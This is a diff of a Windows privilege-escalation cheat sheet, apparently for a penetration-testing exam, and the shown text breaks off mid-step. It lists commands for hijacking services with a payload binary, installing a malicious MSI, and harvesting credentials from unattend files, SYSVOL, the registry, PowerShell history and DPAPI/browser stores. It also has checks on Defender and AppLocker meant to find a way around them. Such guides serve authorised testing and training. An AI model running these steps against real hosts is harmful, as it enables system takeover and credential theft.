@@ -1,13 +1,10 @@
+> <b>Purpose:</b> Turn a low-privilege Windows shell into Administrator or SYSTEM with a repeatable workflow: confirm context, enumerate manually, identify a misconfiguration, exploit it, prove it, and preserve evidence. Automated scanners support the decision; they do not make it.
 
-> <b>Purpose:</b> take a Windows shell to SYSTEM/Administrator by checking services, token privileges, install policies and stored credentials — in that order, with automated scanners only after the manual pass.
+<b>Order:</b> identity → automated baseline → credentials → services → tasks → Windows-specific settings → kernel → applications → advanced local → Active Directory. Stop at the first finding you can actually exploit, and record the evidence before you change anything.
 
-## Why manual first
+> <b>Scope:</b> Phases 1–9 are local Windows privilege escalation. Phase 10 is a separate Active Directory track: a local Administrator on a workstation is not a domain administrator.
 
-winPEAS and PrivescCheck produce hundreds of lines of "possible" findings. The exam scores a <b>decision</b>, not a scan. Manual checks (15-20 minutes) find the intended path; the scanners catch what you missed.
-
-<b>Order:</b> identity → services → tasks → install policy → credentials → tokens → registry → scanner → kernel.
-
-## A. Identity and privileges
+## Phase 1 — Confirm the shell and context
 
 ### Step 01 — Who am I, and what can I do?
 
@@ -20,7 +17,7 @@ whoami /groups
 whoami /all
 ```
 
-<b>Look for:</b> <code>SeImpersonatePrivilege</code>, <code>SeAssignPrimaryTokenPrivilege</code>, <code>SeBackupPrivilege</code>, <code>SeRestorePrivilege</code>, <code>SeTakeOwnershipPrivilege</code>, and membership of <code>Administrators</code>, <code>Backup Operators</code>.<br /><b>Decision:</b> <code>SeImpersonate</code> enabled → Section F (potato). <code>SeBackup</code> → dump SAM/SYSTEM. Admin group but unelevated (UAC) → try <code>runas</code>/UAC bypass only if the token allows.<br /><b>Next:</b> Step 02.<br /><b>Common mistake:</b> stopping at <code>whoami</code>. The <b>privileges</b> list is the single highest-value output on Windows.<br /><b>Evidence:</b> the <code>whoami /priv</code> block.
+<b>Purpose:</b> establish the account, its groups and every token privilege before choosing a path.<br /><b>Prerequisites:</b> any interactive or semi-interactive Windows shell.<br /><b>Look for:</b> <code>SeImpersonatePrivilege</code>, <code>SeAssignPrimaryTokenPrivilege</code>, <code>SeBackupPrivilege</code>, <code>SeRestorePrivilege</code>, <code>SeTakeOwnershipPrivilege</code>, <code>SeDebugPrivilege</code>, and membership of <code>Administrators</code> or <code>Backup Operators</code>.<br /><b>Decision:</b> <code>SeImpersonate</code> enabled → Step 45 to confirm, then Step 63 for the exploit. <code>SeBackup</code> → Step 46. <code>SeTakeOwnership</code> → Step 47. <code>SeDebug</code> → Step 48. Admin group but Medium integrity → Step 43 (UAC).<br /><b>Next step:</b> 02<br /><b>Next:</b> record the exact privilege line that justifies the chosen path.<br /><b>Common mistake:</b> stopping at <code>whoami</code>. The privilege list is the single highest-value output on Windows.<br /><b>Evidence:</b> the full <code>whoami /priv</code> and <code>whoami /groups</code> output.
 
 ### Step 02 — System and patch level
 
@@ -31,7 +28,7 @@ systeminfo
 wmic qfe get Caption,HotFixID,InstalledOn
 ```
 
-<b>Look for:</b> OS build, architecture, hotfix list, install date.<br /><b>Decision:</b> an old build missing a specific patch → Section I. A modern build → configuration/credential paths, not kernel exploits.<br /><b>Next:</b> Step 03.<br /><b>Common mistake:</b> using <code>systeminfo</code> alone to claim "unpatched". Compare the <b>build number</b> with the advisory's fixed build.<br /><b>Evidence:</b> OS name, build, and the hotfix list.
+<b>Purpose:</b> capture the OS name, build, architecture, install date and hotfix list.<br /><b>Prerequisites:</b> any user shell. <code>wmic</code> is deprecated on newer builds but still present on most exam images.<br /><b>Look for:</b> the exact build number, <code>System Type</code> (x64/x86), and missing security updates.<br /><b>Decision:</b> an old build with a matching local privilege-escalation CVE → Phase 7. A current build → configuration and credential paths first.<br /><b>Next step:</b> 03<br /><b>Next:</b> keep the full output; WES-NG needs it in Step 51.<br /><b>Common mistake:</b> calling a host "unpatched" from <code>systeminfo</code> alone. Compare the build with the advisory's fixed build.<br /><b>Evidence:</b> OS name, build, architecture and hotfix list.
 
 ### Step 03 — Local users and administrators
 
@@ -41,97 +38,127 @@ wmic qfe get Caption,HotFixID,InstalledOn
 net user
 net localgroup administrators
 net localgroup "Remote Desktop Users"
+net localgroup "Backup Operators"
 ```
 
-<b>Look for:</b> non-standard accounts, a service account in Administrators, guest enabled.<br /><b>Decision:</b> a service account with a weak password → credential path. No second admin account → focus on privilege escalation, not lateral movement.<br /><b>Next:</b> Section B.<br /><b>Common mistake:</b> assuming an account called <code>svc_backup</code> is unprivileged. Check its groups.<br /><b>Evidence:</b> the group listing.
+<b>Purpose:</b> identify privileged local accounts, service accounts and remote-access groups.<br /><b>Prerequisites:</b> any user shell; some group queries can be restricted by policy.<br /><b>Look for:</b> non-standard accounts, a service account in <code>Administrators</code>, Guest enabled, or an unexpected <code>Backup Operators</code> member.<br /><b>Decision:</b> a service account with a weak or reused password → credential path. No second admin → focus on local privilege escalation, not lateral movement.<br /><b>Next step:</b> 04<br /><b>Next:</b> check the current token's integrity level before assuming the group membership is usable.<br /><b>Common mistake:</b> assuming <code>svc_backup</code> is unprivileged. Read its groups.<br /><b>Evidence:</b> the group listings and any unusual account.
 
-## B. Services
-
-### Step 04 — Enumerate services and their binaries
+### Step 04 — Confirm the integrity level and logon type
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
 
 ```shen
-wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\"
-sc query state= all
+whoami /groups | findstr /i "Mandatory Label"
+whoami /all
+query user
 ```
 
-<b>Look for:</b> auto-start services whose binary path is <b>unquoted and contains spaces</b>, or lives in a user-writable directory.<br /><b>Decision:</b> unquoted path with spaces → Step 05. Writable binary/directory → Step 06.<br /><b>Next:</b> Step 05.<br /><b>Common mistake:</b> only looking at running services. Stopped auto-start services are equally exploitable and less noticed.<br /><b>Evidence:</b> the service name and its exact <code>PathName</code>.
-
-### Step 05 — Unquoted service path
-
-<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Documented
-
-```shen
-sc qc <SERVICE_NAME>
-icacls "C:\Program Files\Vulnerable App"
+```powershell
+whoami /groups | Select-String "Mandatory Label"
+Get-Process -Id $PID | Select-Object Id, ProcessName, SessionId
 ```
 
-<b>Look for:</b> <code>BINARY_PATH_NAME : C:\Program Files\Vulnerable App\service.exe</code> — no quotes, spaces in the path.<br /><b>Decision:</b> you can write to <code>C:\Program.exe</code> or <code>C:\Program Files\Vulnerable.exe</code> → drop a payload there, then restart the service. No write access → dead end.<br /><b>Next:</b> Step 07 (payload) then <code>sc stop/start</code>.<br /><b>Common mistake:</b> testing writability by trying to create the file. Use <code>icacls</code> first, and clean up anything you create.<br /><b>Evidence:</b> the service config plus the writable directory.
+<b>Purpose:</b> distinguish a true high-integrity Administrator token from a UAC-filtered Medium token, and understand the logon context.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> <code>Mandatory Label\Medium Mandatory Level</code> versus <code>High</code> or <code>System</code>; <code>LOGON_TYPE</code> values such as <code>Interactive</code>, <code>Network</code> or <code>Service</code>.<br /><b>Decision:</b> High or System → go to Step 83 and prove the flag. Medium with <code>Administrators</code> → Step 43. Network logon → the token may lack local privileges; get an interactive shell first.<br /><b>Next step:</b> 05<br /><b>Next:</b> check the endpoint protection posture before running tools.<br /><b>Common mistake:</b> treating membership of <code>Administrators</code> as an elevated token. UAC filtering is the usual reason "admin" commands fail.<br /><b>Evidence:</b> the integrity label and logon type.
 
-### Step 06 — Replace a service binary
+### Step 05 — Check Windows Defender status
+
+<b>Priority:</b> Core · <b>Run on:</b> Windows · <b>Status:</b> Documented
+
+```powershell
+Get-MpComputerStatus | Select-Object AntivirusEnabled, RealTimeProtectionEnabled, AntispywareEnabled, IsTamperProtected
+Get-MpPreference | Select-Object DisableRealtimeMonitoring, ExclusionPath, ExclusionProcess
+```
+
+<b>Purpose:</b> learn whether payloads and known tools are likely to be quarantined before choosing an execution path.<br /><b>Prerequisites:</b> PowerShell; the Defender module is present on Windows 10/11 and Server 2016+.<br /><b>Look for:</b> <code>True</code>/<code>False</code> for each protection flag and any existing exclusions.<br /><b>Decision:</b> real-time protection enabled → expect tooling to be blocked; prefer built-in binaries, in-memory execution or an approved bypass. Disabled → fewer obstacles, but still log every action.<br /><b>Next step:</b> 06<br /><b>Next:</b> read the effective AppLocker policy before executing anything.<br /><b>Common mistake:</b> assuming the exam image matches your lab image. Query the actual state.<br /><b>Evidence:</b> the cmdlet output showing the protection flags.
+
+### Step 06 — Read the effective AppLocker policy
+
+<b>Priority:</b> Core · <b>Run on:</b> Windows · <b>Status:</b> Documented
+
+```powershell
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections
+Get-AppLockerPolicy -Effective -Xml
+```
+
+<b>Purpose:</b> determine which binaries and paths are allowed to execute.<br /><b>Prerequisites:</b> the <code>AppLocker</code> PowerShell module and permissions to read the effective policy; the cmdlet-only query was not run against a live host for this note.<br /><b>Look for:</b> rule collections and enforcement mode (<code>Enforce</code> versus <code>AuditOnly</code>), especially rules covering user-writable paths.<br /><b>Decision:</b> enforced rules block unsigned binaries from user-writable paths → use a signed binary or an allowed location. Audit-only → execution is logged but not blocked.<br /><b>Next step:</b> 07<br /><b>Next:</b> pick an execution path that fits the policy, then verify with <code>whoami</code>.<br /><b>Common mistake:</b> reading the local GPO instead of the effective policy; merged domain rules can differ.<br /><b>Evidence:</b> the <code>-Effective</code> output and the enforcement mode you relied on.
+
+## Phase 2 — Automated enumeration
+
+### Step 07 — winPEAS
 
 <b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
 
 ```shen
-icacls "C:\Path\To\service.exe"
-sc config <SERVICE_NAME> binpath= "C:\temp\shell.exe"
-sc stop <SERVICE_NAME>
-sc start <SERVICE_NAME>
+.\winPEASx64.exe
 ```
 
-<b>Look for:</b> <code>(F)</code> or <code>(M)</code> for your user on the binary or its directory, or <code>SERVICE_CHANGE_CONFIG</code> rights.<br /><b>Decision:</b> can change the path → point it at your payload. Can only overwrite the file → back it up first.<br /><b>Next:</b> the service starts as SYSTEM and runs your payload.<br /><b>Common mistake:</b> not restoring the original binary. A broken service can break the box for later steps.<br /><b>Evidence:</b> before/after <code>sc qc</code>, and the shell.
+<b>Purpose:</b> get a broad first-pass inventory of services, permissions, credentials, policies and known vulnerabilities.<br /><b>Prerequisites:</b> transfer <code>winPEASx64.exe</code> (or <code>winPEASany.exe</code>) to a writable directory; expect Defender to flag it.<br /><b>Look for:</b> red "known vulnerability" blocks, unquoted service paths, writable service binaries, <code>AlwaysInstallElevated</code>, stored credentials and auto-logon values.<br /><b>Decision:</b> every red block still needs manual confirmation. Pick the highest-value finding and verify it in the matching phase; do not paste the scan as the finding.<br /><b>Next step:</b> 08<br /><b>Next:</b> cross-check with PrivescCheck and a manual pass.<br /><b>Common mistake:</b> treating a scanner's "possible" line as exploitable. Confirm the ACL, the build or the credential first.<br /><b>Evidence:</b> the scan output as an appendix, plus the manually confirmed finding.
 
-### Step 07 — Service permissions audit
+### Step 08 — PrivescCheck
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```powershell
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended"
+```
+
+<b>Purpose:</b> produce a quieter, structured set of findings that is easier to verify and report than winPEAS.<br /><b>Prerequisites:</b> <code>PrivescCheck.ps1</code> on the target; dot-source it before calling the cmdlet.<br /><b>Look for:</b> findings with severity, service and registry misconfigurations, policy checks and credential locations.<br /><b>Decision:</b> use the report to prioritise the manual phases; confirm each finding before exploiting it.<br /><b>Next step:</b> 09<br /><b>Next:</b> check host-specific detail that scanners often summarise away.<br /><b>Common mistake:</b> running it without <code>-Extended</code> and missing policy checks.<br /><b>Evidence:</b> the exported report and the confirmed finding.
+
+### Step 09 — Seatbelt
 
 <b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
 
 ```shen
-accesschk.exe /accepteula -uwcqv "Authenticated Users" *
-accesschk.exe /accepteula -uwcqv "Users" *
+Seatbelt.exe -group=all -full
+Seatbelt.exe -group=system -full
 ```
 
-<b>Look for:</b> <code>SERVICE_ALL_ACCESS</code>, <code>SERVICE_CHANGE_CONFIG</code>, <code>SERVICE_START</code> on a service running as SYSTEM.<br /><b>Decision:</b> <code>CHANGE_CONFIG</code> → Step 06. <code>SERVICE_STOP/START</code> only → hijack the binary path indirectly.<br /><b>Next:</b> Step 06.<br /><b>Common mistake:</b> running accesschk without <code>/accepteula</code> in a non-interactive shell — it hangs on the EULA prompt.<br /><b>Evidence:</b> the permission line for the service.
+<b>Purpose:</b> collect host, user, security-policy and configuration data in a readable form.<br /><b>Prerequisites:</b> <code>Seatbelt.exe</code> and .NET Framework on the target.<br /><b>Look for:</b> autologon credentials, saved run keys, firewall state, local groups, patch level and interesting environment variables.<br /><b>Decision:</b> use Seatbelt for context and evidence; route any privilege finding to the matching phase.<br /><b>Next step:</b> 10<br /><b>Next:</b> check PowerShell-specific privilege paths.<br /><b>Common mistake:</b> running the full group and drowning in output. Start with <code>-group=system</code> when you only need host context.<br /><b>Evidence:</b> the relevant Seatbelt section, not the whole dump.
 
-## C. Scheduled tasks
+### Step 10 — PowerUp
 
-### Step 08 — Enumerate tasks and their files
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```powershell
+powershell -ep bypass -c ". .\PowerUp.ps1; Invoke-AllChecks"
+```
+
+<b>Purpose:</b> enumerate common Windows privilege-escalation conditions with a PowerShell-native tool.<br /><b>Prerequisites:</b> <code>PowerUp.ps1</code> on the target and permission to run PowerShell scripts.<br /><b>Look for:</b> <code>Get-ServiceUnquoted</code>, <code>Get-ModifiableService</code>, <code>Get-ModifiableServiceFile</code>, <code>Get-ModifiableRegistryAutoRun</code> and <code>Get-RegistryAlwaysInstallElevated</code> results.<br /><b>Decision:</b> a modifiable service → Phase 4. A writable autorun → Phase 5. AlwaysInstallElevated → Phase 6.<br /><b>Next step:</b> 11<br /><b>Next:</b> verify the ACL before changing anything.<br /><b>Common mistake:</b> trusting a "modifiable" result without checking whether the current token can actually write there.<br /><b>Evidence:</b> the function name, the target path and the ACL.
+
+### Step 11 — SharpUp
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+SharpUp.exe audit
+```
+
+<b>Purpose:</b> run a C# audit for service, task, registry and policy misconfigurations without PowerShell.<br /><b>Prerequisites:</b> <code>SharpUp.exe</code> and .NET Framework; useful when PowerShell is restricted.<br /><b>Look for:</b> modifiable services, unquoted paths, writable task actions, <code>AlwaysInstallElevated</code> and weak service permissions.<br /><b>Decision:</b> route each finding to the matching phase and confirm it manually.<br /><b>Next step:</b> 12<br /><b>Next:</b> check for exploit suggestions only after a manual finding exists.<br /><b>Common mistake:</b> using SharpUp as a replacement for reading the service ACL yourself.<br /><b>Evidence:</b> the audit output and the confirmed target.
+
+### Step 12 — Metasploit local exploit suggester
+
+<b>Priority:</b> Conditional · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+msfconsole -q -x "use post/multi/recon/local_exploit_suggester; set SESSION 1; run; exit"
+```
+
+<b>Purpose:</b> map an existing Meterpreter session to local exploit modules.<br /><b>Prerequisites:</b> an active Meterpreter session and a matching Metasploit installation.<br /><b>Look for:</b> modules whose target build and architecture match the host.<br /><b>Decision:</b> a suggestion is a lead, not proof. Verify the build and read the module before running it; prefer configuration flaws.<br /><b>Next step:</b> 13<br /><b>Next:</b> triage the suggestions against the manual findings.<br /><b>Common mistake:</b> firing every suggested module. Kernel exploits can crash the host.<br /><b>Evidence:</b> the suggestion list and the module you chose, with the build justification.
+
+### Step 13 — Triage automated output
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
 
-```shen
-schtasks /query /fo LIST /v
-schtasks /query /fo LIST /v | findstr /i "TaskName Run As"
+```powershell
+Select-String -Path C:\temp\winpeas.txt -Pattern "SEVERE|HIGH|Credentials|AlwaysInstallElevated|Unquoted"
+Get-Content C:\temp\PrivescCheck.txt | Select-String -Pattern "High|Medium"
 ```
 
-<b>Look for:</b> tasks running as SYSTEM/Administrator that execute a script in a writable location.<br /><b>Decision:</b> writable script → replace it (back it up). Task file writable but not the action → check the task's XML permissions.<br /><b>Next:</b> wait for the trigger, or <code>schtasks /run /tn "<TASK>"</code>.<br /><b>Common mistake:</b> assuming all tasks run as SYSTEM. Read the "Run As User" line.<br /><b>Evidence:</b> the task name, action path, and run-as user.
+<b>Purpose:</b> reduce scanner output to a short, ranked list of findings you can verify.<br /><b>Prerequisites:</b> saved scanner output in a known path.<br /><b>Look for:</b> findings that match a phase in this page and a command you can actually run.<br /><b>Decision:</b> pick one finding, verify it, exploit it, and only then return to the list. Do not run four scanners in a row.<br /><b>Next step:</b> 14<br /><b>Next:</b> start with credentials because they are usually the shortest path.<br /><b>Common mistake:</b> treating scanner severity as exploitability. The report needs your confirmation.<br /><b>Evidence:</b> the shortlist and the verification command for each item.
 
-## D. Install policy
+## Phase 3 — Credential hunting
 
-### Step 09 — AlwaysInstallElevated
-
-<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
-
-```shen
-reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-```
-
-<b>Look for:</b> <b>both</b> values <code>0x1</code>.<br /><b>Decision:</b> both set → Step 10. Only one set → not exploitable; move on.<br /><b>Next:</b> Step 10.<br /><b>Common mistake:</b> seeing <code>0x1</code> in one hive and declaring victory. The policy requires <b>both</b> HKLM and HKCU.<br /><b>Evidence:</b> both registry outputs.
-
-### Step 10 — MSI payload
-
-<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
-
-```shen
-msiexec /quiet /qn /i C:\temp\shell.msi
-```
-
-<b>Look for:</b> a SYSTEM shell on your listener.<br /><b>Decision:</b> no callback → check the MSI architecture (x86 vs x64) and your listener.<br /><b>Next:</b> proof.<br /><b>Common mistake:</b> building the MSI on the target with a tool that is not present. Generate it on Kali and transfer it.<br /><b>Evidence:</b> the registry state, the MSI command, and the resulting shell.
-
-## E. Credentials on the box
-
-### Step 11 — Stored credentials and common files
+### Step 14 — Stored credentials and common files
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
 
@@ -143,9 +170,613 @@ type C:\Windows\System32\sysprep\sysprep.inf 2>nul
 reg query HKLM\SOFTWARE\<VENDOR> /s /f password 2>nul
 ```
 
-<b>Look for:</b> saved RDP/domain credentials in <code>cmdkey</code>, base64 passwords in <code>unattend.xml</code>, plaintext service passwords in the registry.<br /><b>Decision:</b> a credential is found → <code>runas /savecred</code> or PsExec with it. No credential → Section F.<br /><b>Next:</b> validate the credential.<br /><b>Common mistake:</b> reading <code>unattend.xml</code> and skipping the base64 decode. <code>echo <B64> | base64 -d</code> (or PowerShell) reveals the password.<br /><b>Evidence:</b> the file path and the recovered credential.
+<b>Purpose:</b> collect credentials that are already usable without cracking.<br /><b>Prerequisites:</b> any user shell; some paths require read access.<br /><b>Look for:</b> saved RDP/domain credentials in <code>cmdkey</code>, base64 passwords in <code>unattend.xml</code>, plaintext service passwords in the registry.<br /><b>Decision:</b> a credential is found → validate it with <code>runas /savecred</code> or a remote execution tool. No credential → continue to the dedicated checks below.<br /><b>Next step:</b> 15<br /><b>Next:</b> enumerate saved credentials in the current user's vault.<br /><b>Common mistake:</b> reading <code>unattend.xml</code> and skipping the base64 decode.<br /><b>Evidence:</b> the file path and the recovered credential (redact it in the final report).
 
-### Step 12 — SAM and SYSTEM (backup privilege)
+### Step 15 — Enumerate saved credentials with cmdkey
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+cmdkey /list
+runas /savecred /user:<USER> cmd.exe
+```
+
+<b>Purpose:</b> find and use credentials saved in the current user's Credential Manager.<br /><b>Prerequisites:</b> the current user must have saved credentials; <code>runas /savecred</code> works only for the same user context.<br /><b>Look for:</b> target names such as <code>Domain:interactive=DOMAIN\user</code> or <code>LegacyGeneric</code> entries.<br /><b>Decision:</b> a saved credential is listed → try <code>runas /savecred</code> with that user. If it opens a shell, check the new token with <code>whoami /priv</code>.<br /><b>Next step:</b> 16<br /><b>Next:</b> inspect deployment files for plaintext or base64 passwords.<br /><b>Common mistake:</b> assuming the saved credential has administrator rights. Validate the resulting token.<br /><b>Evidence:</b> the <code>cmdkey /list</code> entry and the resulting <code>whoami</code>.
+
+### Step 16 — Read unattend and sysprep files
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+type C:\Windows\Panther\unattend.xml
+type C:\Windows\System32\Sysprep\unattend.xml
+type C:\Windows\System32\Sysprep\sysprep.inf
+type C:\unattend.xml
+```
+
+```powershell
+[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('<BASE64_BLOB>'))
+```
+
+<b>Purpose:</b> recover the local administrator password that an unattended installation left behind.<br /><b>Prerequisites:</b> read access to the Panther/Sysprep directories; these files are often readable by users.<br /><b>Look for:</b> <code>&lt;Password&gt;</code>, <code>&lt;AdministratorPassword&gt;</code>, <code>AutoLogon</code> and base64-encoded values.<br /><b>Decision:</b> a password is recovered → validate it locally or over SMB/WinRM. Base64 is encoding, not encryption.<br /><b>Next step:</b> 17<br /><b>Next:</b> check SYSVOL for Group Policy Preferences passwords.<br /><b>Common mistake:</b> treating a base64 blob as a hash. Decode it first.<br /><b>Evidence:</b> the file path, the encoded value and the decoded credential.
+
+### Step 17 — Find Group Policy Preferences cpassword
+
+<b>Priority:</b> Conditional · <b>Run on:</b> either · <b>Status:</b> Syntax Checked
+
+```shen
+findstr /S /I cpassword \\<DOMAIN>\SYSVOL\<DOMAIN>\Policies\*.xml
+```
+
+```bash
+gpp-decrypt <BASE64_BLOB>
+```
+
+<b>Purpose:</b> recover passwords stored in Group Policy Preferences XML files.<br /><b>Prerequisites:</b> domain-joined host and read access to SYSVOL; <code>gpp-decrypt</code> on Kali for the offline step.<br /><b>Look for:</b> <code>cpassword="..."</code> in <code>Groups.xml</code>, <code>Services.xml</code> or <code>ScheduledTasks.xml</code>.<br /><b>Decision:</b> a cpassword is found → decrypt it and validate the account. This is a domain credential path, so record it for Phase 10 as well.<br /><b>Next step:</b> 18<br /><b>Next:</b> check autologon values stored in the registry.<br /><b>Common mistake:</b> assuming the key is still valid. Microsoft patched new GPP writes, but existing values remain readable.<br /><b>Evidence:</b> the XML path, the cpassword and the decrypted credential.
+
+### Step 18 — Check autologon registry values
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AutoAdminLogon
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+```
+
+<b>Purpose:</b> recover credentials left in the Winlogon autologon configuration.<br /><b>Prerequisites:</b> read access to the Winlogon key; <code>DefaultPassword</code> is sometimes readable by users.<br /><b>Look for:</b> <code>AutoAdminLogon = 1</code> and a non-empty <code>DefaultPassword</code>.<br /><b>Decision:</b> a password is present → validate it with <code>runas</code> or a remote execution tool. If only the username is present, look for the password elsewhere.<br /><b>Next step:</b> 19<br /><b>Next:</b> read the current user's PowerShell history.<br /><b>Common mistake:</b> assuming the value is current. Test it before building a path around it.<br /><b>Evidence:</b> the three registry values.
+
+### Step 19 — Read PowerShell console history
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+type %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+```
+
+```powershell
+Get-Content (Get-PSReadLineOption).HistorySavePath
+```
+
+<b>Purpose:</b> find commands, passwords and paths that an administrator typed in PowerShell.<br /><b>Prerequisites:</b> the current user can read the profile; PSReadLine history is per-user.<br /><b>Look for:</b> <code>net user</code>, <code>runas</code>, connection strings, passwords passed as arguments, and paths to scripts.<br /><b>Decision:</b> a credential or a privileged script path is found → validate it. A path alone → check its ACL in Phase 4 or 5.<br /><b>Next step:</b> 20<br /><b>Next:</b> inspect IIS and application configuration files.<br /><b>Common mistake:</b> only checking the current user. Other profiles may have readable history files.<br /><b>Evidence:</b> the relevant history lines.
+
+### Step 20 — Inspect IIS and application config files
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+type C:\inetpub\wwwroot\web.config
+%windir%\system32\inetsrv\appcmd.exe list apppool /text:*
+```
+
+```powershell
+Get-ChildItem C:\inetpub -Filter web.config -Recurse -ErrorAction SilentlyContinue
+```
+
+<b>Purpose:</b> recover database and service credentials from web application configuration.<br /><b>Prerequisites:</b> IIS or another web application installed; some <code>appcmd</code> queries need elevation.<br /><b>Look for:</b> <code>connectionString</code>, <code>password=</code>, <code>userName=</code>, application pool identities and machine-key settings.<br /><b>Decision:</b> a credential is found → validate it locally or against another service. A writable web root → consider a web shell as a separate path.<br /><b>Next step:</b> 21<br /><b>Next:</b> search other common configuration locations.<br /><b>Common mistake:</b> reading only <code>web.config</code> at the root; virtual directories have their own files.<br /><b>Evidence:</b> the config path and the credential context.
+
+### Step 21 — Search for credential-bearing files
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+findstr /S /I /M "password" C:\ProgramData\*.config C:\ProgramData\*.xml C:\inetpub\wwwroot\*.config
+```
+
+```powershell
+Get-ChildItem -Path C:\Users\Public, C:\ProgramData -Include *.config, *.ini, *.xml, *.txt -Recurse -ErrorAction SilentlyContinue |
+  Select-String -Pattern "password|passwd|pwd|connectionString"
+```
+
+<b>Purpose:</b> find credentials in scripts, configuration files and deployment leftovers.<br /><b>Prerequisites:</b> read access to the searched directories; keep the scope narrow to avoid a long scan.<br /><b>Look for:</b> plaintext passwords, connection strings, API keys and service-account names.<br /><b>Decision:</b> a credential is found → validate it. A path to a privileged script → check its ACL.<br /><b>Next step:</b> 22<br /><b>Next:</b> check DPAPI and browser stores.<br /><b>Common mistake:</b> scanning all of <code>C:\</code> and timing out. Start with <code>ProgramData</code>, <code>inetpub</code> and user profiles.<br /><b>Evidence:</b> the file path and the matching line.
+
+### Step 22 — DPAPI and browser credential stores
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```powershell
+Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force
+Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" -Force
+Get-ChildItem "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data" -Force
+```
+
+```shen
+SharpDPAPI.exe credentials
+SharpChrome.exe logins
+```
+
+<b>Purpose:</b> recover credentials protected by the current user's DPAPI master key.<br /><b>Prerequisites:</b> code execution as the target user; DPAPI decryption is user-context dependent. Browser databases may be locked while the browser is running.<br /><b>Look for:</b> Credential Manager blobs, browser login databases, cookies and saved sessions.<br /><b>Decision:</b> a credential is recovered → validate it. If the user is not the one you need, look for another profile or a privileged process token.<br /><b>Next step:</b> 23<br /><b>Next:</b> move to service misconfigurations if credentials do not yield elevation.<br /><b>Common mistake:</b> copying the browser database while the browser is open and getting a locked file. Copy it first, then parse the copy.<br /><b>Evidence:</b> the source path and the recovered credential context.
+
+## Phase 4 — Service misconfigurations
+
+### Step 23 — Enumerate services and their binaries
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\"
+sc query state= all
+```
+
+<b>Purpose:</b> build the service inventory and identify auto-start services whose binaries are outside <code>C:\Windows</code>.<br /><b>Prerequisites:</b> any user shell. <code>wmic</code> is deprecated on newer builds; use the PowerShell equivalent if it is missing.<br /><b>Look for:</b> auto-start services with unquoted paths containing spaces, or binaries in user-writable directories.<br /><b>Decision:</b> unquoted path with spaces → Step 24. Writable binary or directory → Step 25 or Step 28. Weak service ACL → Step 26.<br /><b>Next step:</b> 24<br /><b>Next:</b> inspect the exact binary path of each candidate.<br /><b>Common mistake:</b> only looking at running services. Stopped auto-start services are equally exploitable and less noticed.<br /><b>Evidence:</b> the service name and its exact <code>PathName</code>.
+
+### Step 24 — Unquoted service path
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+sc qc <SERVICE_NAME>
+icacls "C:\Program Files\Vulnerable App"
+```
+
+<b>Purpose:</b> confirm that a service path is unquoted and that a parent directory is writable.<br /><b>Prerequisites:</b> the service name from Step 23; write access to one of the candidate paths; the ability to stop and start the service (usually an elevated shell).<br /><b>Look for:</b> <code>BINARY_PATH_NAME : C:\Program Files\Vulnerable App\service.exe</code> with no quotes and spaces in the path.<br /><b>Decision:</b> you can write to <code>C:\Program.exe</code> or <code>C:\Program Files\Vulnerable.exe</code> → drop a payload there, then restart the service. No write access → dead end.<br /><b>Next step:</b> 25<br /><b>Next:</b> replace or repoint the binary only after checking the ACL.<br /><b>Common mistake:</b> testing writability by creating the file. Use <code>icacls</code> first, and clean up anything you create.<br /><b>Evidence:</b> the service config plus the writable directory.
+
+### Step 25 — Replace a service binary
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+icacls "C:\Path\To\service.exe"
+sc config <SERVICE_NAME> binpath= "C:\temp\shell.exe"
+sc stop <SERVICE_NAME>
